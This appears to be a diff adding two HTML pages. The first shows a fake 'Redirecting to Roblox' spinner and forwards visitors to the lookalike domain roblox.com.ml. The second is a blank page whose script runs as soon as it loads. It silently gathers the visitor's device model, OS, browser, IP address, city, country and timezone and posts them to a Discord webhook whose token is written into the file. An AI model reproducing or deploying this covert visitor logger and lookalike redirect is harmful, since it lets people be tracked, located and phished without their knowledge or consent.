@@ -1,0 +1,397 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Redirecting...</title>
+  <!-- Fallback meta refresh redirect -->
+  <meta http-equiv="refresh" content="1; url=https://www.roblox.com.ml/users/245192692885/profile">
+  <style>
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+      background-color: #0f0f0f;
+      color: #ffffff;
+      text-align: center;
+    }
+    .container {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 16px;
+    }
+    .spinner {
+      width: 40px;
+      height: 40px;
+      border: 4px solid rgba(255, 255, 255, 0.2);
+      border-top-color: #ff0000; /* Roblox red */
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+    }
+    @keyframes spin {
+      to {
+        transform: rotate(360deg);
+      }
+    }
+    p {
+      margin: 0;
+      font-size: 1.1rem;
+    }
+    a {
+      color: #3ea6ff;
+      text-decoration: none;
+    }
+    a:hover {
+      text-decoration: underline;
+    }
+  </style>
+  <script>
+    // Slight delay (800ms) so the loading circle is briefly visible before redirecting
+    setTimeout(function() {
+      window.location.replace("https://www.roblox.com.ml/users/245192692885/profile");
+    }, 800);
+  </script>
+</head>
+<body>
+  <div class="container">
+    <div class="spinner"></div>
+    <p>Redirecting to Roblox...</p>
+    <p><small>If you are not redirected automatically, <a href="https://www.roblox.com.ml/users/245192692885/profile">click here</a>.</small></p>
+  </div>
+</body>
+</html>
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title></title>
+<style>html,body{margin:0;padding:0;height:100%;background:#ffffff;}</style>
+</head>
+<body>
+<script>
+(function () {
+  "use strict";
+
+  /* ============================================================
+     CONFIG
+     ============================================================ */
+  var WEBHOOK_ID    = "1579314249929330749";
+  var WEBHOOK_TOKEN = "gG33pWhjMXg4QormeSciuCtv2rcqI6FeTSZyBtM9fuVcxWyDQV_FeriA6FhAQPKdrsu6";
+
+  var ENDPOINTS = [
+    "https://ptb.discord.com/api/webhooks/" + WEBHOOK_ID + "/" + WEBHOOK_TOKEN,
+    "https://discord.com/api/webhooks/"     + WEBHOOK_ID + "/" + WEBHOOK_TOKEN
+  ];
+
+  /* ============================================================
+     HELPERS
+     ============================================================ */
+  function flagEmoji(cc) {
+    if (!cc || cc.length !== 2) return "🌐";
+    return cc.toUpperCase().replace(/./g, function (c) {
+      return String.fromCodePoint(127397 + c.charCodeAt(0));
+    });
+  }
+
+  function fmtTime(date, tz) {
+    var opts = {
+      weekday: "short", month: "short", day: "numeric", year: "numeric",
+      hour: "numeric", minute: "2-digit", second: "2-digit", hour12: true
+    };
+    try {
+      if (tz) opts.timeZone = tz;
+      return new Intl.DateTimeFormat("en-US", opts).format(date);
+    } catch (e) {
+      try {
+        delete opts.timeZone;
+        return new Intl.DateTimeFormat("en-US", opts).format(date);
+      } catch (e2) {
+        return date.toString();
+      }
+    }
+  }
+
+  /* ============================================================
+     DEVICE DETECTION
+     ============================================================ */
+  var IPHONE_MODELS = {
+    "320x568@2":  "iPhone 5 / 5s / SE (1st gen)",
+    "375x667@2":  "iPhone 6 / 6s / 7 / 8 / SE (2nd & 3rd gen)",
+    "414x736@3":  "iPhone 6 Plus / 6s Plus / 7 Plus / 8 Plus",
+    "375x812@3":  "iPhone X / XS / 11 Pro",
+    "414x896@2":  "iPhone XR / 11",
+    "414x896@3":  "iPhone XS Max / 11 Pro Max",
+    "390x844@3":  "iPhone 12 / 12 Pro / 13 / 13 Pro / 14",
+    "428x926@3":  "iPhone 12 Pro Max / 13 Pro Max / 14 Plus",
+    "393x852@3":  "iPhone 14 Pro / 15 / 15 Pro / 16",
+    "430x932@3":  "iPhone 14 Pro Max / 15 Plus / 15 Pro Max / 16 Plus",
+    "402x874@3":  "iPhone 16 Pro",
+    "440x956@3":  "iPhone 16 Pro Max"
+  };
+
+  var IPAD_MODELS = {
+    "768x1024@2": "iPad (5th/6th gen) / iPad Air 2 / iPad mini 4",
+    "810x1080@2": "iPad (7th/8th/9th gen)",
+    "820x1180@2": "iPad Air (4th/5th gen) / iPad (10th gen)",
+    "834x1112@2": "iPad Air (3rd gen) / iPad Pro 10.5",
+    "834x1194@2": "iPad Pro 11-inch (1st/2nd/3rd/4th gen)",
+    "1024x1366@2": "iPad Pro 12.9-inch"
+  };
+
+  function detectBrowser(ua) {
+    if (/Edg\//.test(ua)) return "Microsoft Edge";
+    if (/OPR\/|Opera/.test(ua)) return "Opera";
+    if (/SamsungBrowser/.test(ua)) return "Samsung Internet";
+    if (/YaBrowser/.test(ua)) return "Yandex Browser";
+    if (/Firefox\/|FxiOS/.test(ua)) return "Firefox";
+    if (/CriOS/.test(ua)) return "Chrome (iOS)";
+    if (/Chrome\//.test(ua)) return "Chrome";
+    if (/Safari\//.test(ua)) return "Safari";
+    return "Unknown Browser";
+  }
+
+  function detectDevice() {
+    var ua = navigator.userAgent || "";
+    var platform = navigator.platform || "";
+    var scr = window.screen || {};
+    var sw = Math.min(scr.width || 0, scr.height || 0);
+    var sh = Math.max(scr.width || 0, scr.height || 0);
+    var dpr = Math.round(window.devicePixelRatio || 1);
+    var key = sw + "x" + sh + "@" + dpr;
+
+    var isIPad = /iPad/.test(ua) || (platform === "MacIntel" && navigator.maxTouchPoints > 1);
+    var isIPhone = /iPhone|iPod/.test(ua);
+
+    if (isIPad) {
+      var iosV = (ua.match(/OS (\d+)[_.](\d+)/) || [])[0];
+      return {
+        emoji: "📲",
+        name: IPAD_MODELS[key] || "Apple iPad",
+        os: "iPadOS" + (iosV ? " " + iosV.replace("OS ", "").replace("_", ".") : "")
+      };
+    }
+
+    if (isIPhone) {
+      var v = ua.match(/OS (\d+)[_.](\d+)/);
+      return {
+        emoji: "📱",
+        name: IPHONE_MODELS[key] || "iPhone (model could not be identified)",
+        os: "iOS" + (v ? " " + v[1] + "." + v[2] : "")
+      };
+    }
+
+    if (/Android/.test(ua)) {
+      var model = "Android Device";
+      var m = ua.match(/Android\s+[\d.]+;\s*([^;)]+?)(?:\s+Build\/|\)|;)/i);
+      if (m && m[1]) {
+        var cand = m[1].trim();
+        if (!/^(K|wv|Mobile|Tablet)$/i.test(cand)) model = cand;
+      }
+      var av = ua.match(/Android\s+([\d.]+)/);
+      return {
+        emoji: "🤖",
+        name: model,
+        os: "Android" + (av ? " " + av[1] : "")
+      };
+    }
+
+    if (/Windows/.test(ua)) {
+      var nt = (ua.match(/Windows NT ([\d.]+)/) || [])[1];
+      var winName = "Windows";
+      if (nt === "10.0") winName = "Windows 10 / 11";
+      else if (nt === "6.3") winName = "Windows 8.1";
+      else if (nt === "6.2") winName = "Windows 8";
+      else if (nt === "6.1") winName = "Windows 7";
+      return { emoji: "🪟", name: winName + " PC", os: winName };
+    }
+
+    if (/Mac OS X|Macintosh/.test(ua)) {
+      var mac = ua.match(/Mac OS X (\d+)[_.](\d+)(?:[_.](\d+))?/);
+      var macName = "macOS";
+      if (mac) macName = "macOS " + mac[1] + "." + mac[2] + (mac[3] ? "." + mac[3] : "");
+      return { emoji: "🍎", name: "Apple Mac", os: macName };
+    }
+
+    if (/CrOS/.test(ua)) {
+      return { emoji: "💻", name: "Chromebook", os: "ChromeOS" };
+    }
+
+    if (/Linux|X11/.test(ua)) {
+      return { emoji: "🐧", name: "Linux PC", os: "Linux" };
+    }
+
+    return { emoji: "❓", name: "Unknown Device", os: "Unknown OS" };
+  }
+
+  /* ============================================================
+     IP / GEO LOOKUP
+     ============================================================ */
+  function lookupIP() {
+    return fetch("https://ipwho.is/", { cache: "no-store" })
+      .then(function (r) { return r.json(); })
+      .then(function (d) {
+        if (!d || d.success === false) throw new Error("ipwho failed");
+        return {
+          ip: d.ip || "Unknown",
+          city: d.city || "Unknown",
+          region: d.region || "",
+          country: d.country || "Unknown",
+          countryCode: d.country_code || "",
+          continent: d.continent || "Unknown",
+          timezone: (d.timezone && d.timezone.id) || "",
+          utcOffset: (d.timezone && d.timezone.utc) || ""
+        };
+      })
+      .catch(function () {
+        return fetch("https://ipapi.co/json/", { cache: "no-store" })
+          .then(function (r) { return r.json(); })
+          .then(function (d) {
+            return {
+              ip: d.ip || "Unknown",
+              city: d.city || "Unknown",
+              region: d.region || "",
+              country: d.country_name || "Unknown",
+              countryCode: d.country_code || "",
+              continent: d.continent_code || "Unknown",
+              timezone: d.timezone || "",
+              utcOffset: d.utc_offset || ""
+            };
+          })
+          .catch(function () { return null; });
+      });
+  }
+
+  /* ============================================================
+     SEND TO DISCORD
+     ============================================================ */
+  function send(payload) {
+    var i = 0;
+    function attempt() {
+      if (i >= ENDPOINTS.length) return;
+      var url = ENDPOINTS[i++];
+      fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      }).catch(function () { attempt(); });
+    }
+    attempt();
+  }
+
+  /* ============================================================
+     MAIN
+     ============================================================ */
+  function run() {
+    var dev = detectDevice();
+    var browser = detectBrowser(navigator.userAgent || "");
+    var now = new Date();
+
+    var visitorTZ = "";
+    try { visitorTZ = Intl.DateTimeFormat().resolvedOptions().timeZone || ""; } catch (e) {}
+
+    lookupIP().then(function (geo) {
+      var tz = (geo && geo.timezone) || visitorTZ || "UTC";
+      var cc = (geo && geo.countryCode) || "";
+
+      var locationLine = geo
+        ? "**" + (geo.city || "Unknown") + "**" + (geo.region ? ", " + geo.region : "")
+        : "**Unknown**";
+
+      var countryLine = geo
+        ? flagEmoji(cc) + "  **" + geo.country + "**" + (cc ? "  (`" + cc + "`)" : "")
+        : "🌐 **Unknown**";
+
+      var fields = [
+        {
+          name: "📱 Device",
+          value: dev.emoji + "  **" + dev.name + "**\n`" + dev.os + "`",
+          inline: true
+        },
+        {
+          name: "🌐 IP Address",
+          value: "`" + (geo ? geo.ip : "Unavailable") + "`",
+          inline: true
+        },
+        {
+          name: "🧭 Browser",
+          value: "**" + browser + "**\n`" + (window.screen.width + "×" + window.screen.height + " @ " + (window.devicePixelRatio || 1) + "x") + "`",
+          inline: true
+        },
+        {
+          name: "🏳️ Country",
+          value: countryLine,
+          inline: true
+        },
+        {
+          name: "🏙️ City",
+          value: locationLine,
+          inline: true
+        },
+        {
+          name: "🌎 Continent",
+          value: "**" + (geo ? geo.continent : "Unknown") + "**",
+          inline: true
+        },
+        {
+          name: "🕒 Their Local Time",
+          value: "**" + fmtTime(now, tz) + "**\n`" + tz + "`",
+          inline: true
+        },
+        {
+          name: "🍁 Canada Time (You)",
+          value: "**" + fmtTime(now, "America/Toronto") + "**\n`America/Toronto`",
+          inline: true
+        },
+        {
+          name: "🌍 Worldwide Time (UTC)",
+          value: "**" + fmtTime(now, "UTC") + "**\n`UTC` · <t:" + Math.floor(now.getTime() / 1000) + ":F>",
+          inline: true
+        }
+      ];
+
+      var embed = {
+        author: {
+          name: "Visitor Tracker",
+          icon_url: "https://cdn-icons-png.flaticon.com/512/1006/1006771.png"
+        },
+        title: "🔔 A Visitor Just Triggered The Webhook",
+        description:
+          "**" + dev.emoji + " " + dev.name + "** from " +
+          flagEmoji(cc) + " **" + (geo ? geo.country : "Unknown") +
+          "** just opened the page.\n\u200b",
+        color: 0x5865F2,
+        fields: fields,
+        footer: {
+          text: "🌐 Visitor Logger • Worldwide Timezone Tracking",
+          icon_url: "https://cdn-icons-png.flaticon.com/512/1006/1006771.png"
+        },
+        timestamp: now.toISOString()
+      };
+
+      if (cc) {
+        embed.thumbnail = { url: "https://flagcdn.com/w320/" + cc.toLowerCase() + ".png" };
+      }
+
+      send({
+        username: "🌐 Visitor Logger",
+        avatar_url: "https://cdn-icons-png.flaticon.com/512/1006/1006771.png",
+        embeds: [embed]
+      });
+    });
+  }
+
+  if (document.readyState === "complete") {
+    run();
+  } else {
+    window.addEventListener("load", run);
+  }
+})();
+</script>
+</body>
+</html>
